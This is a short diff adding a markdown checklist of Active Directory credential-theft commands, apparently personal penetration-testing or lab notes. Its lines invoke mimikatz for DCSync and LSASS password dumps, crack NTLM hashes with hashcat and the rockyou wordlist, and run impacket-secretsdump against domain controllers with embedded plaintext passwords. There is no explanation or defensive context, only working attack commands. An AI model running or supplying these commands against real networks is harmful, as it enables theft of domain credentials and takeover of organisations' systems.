@@ -1,0 +1,6 @@
+- [ ] `.\mimikatz.exe`
+- [ ] `lsadump::dcsync /user:corp\dave`
+- [ ] `hashcat -m 1000 hashes.dcsync /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule --force`
+- [ ] `.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "lsadump::dcsync /user:corp\Administrator" "exit" > output.txt`
+- [ ] `impacket-secretsdump -just-dc-user dave corp.com/jeffadmin:"BrouhahaTungPerorateBroom2023\!"@192.168.50.70`
+- [ ] `impacket-secretsdump -just-dc-user Administrator corp.local/svc_backup:'BackupPass123!'@192.168.10.10`
